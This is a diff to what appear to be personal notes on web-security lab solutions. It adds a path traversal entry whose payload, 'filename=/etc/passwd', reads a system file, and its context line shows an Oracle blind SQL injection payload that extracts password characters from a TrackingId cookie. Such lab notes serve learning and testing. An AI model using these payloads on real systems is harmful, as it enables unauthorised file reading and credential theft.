@@ -24,3 +24,16 @@ TrackingId=xyz'||(SELECT CASE WHEN SUBSTR(password,1,1)='§a§' THEN TO_CHAR(1/0
 ```
 
 ---
+
+## Path traversal
+
+### File path traversal, traversal sequences blocked with absolute path bypass
+
+**Methodology:** Traversal sequences are stripped, but an absolute path works.
+
+**Payload(s):**
+```
+filename=/etc/passwd
+```
+
+---
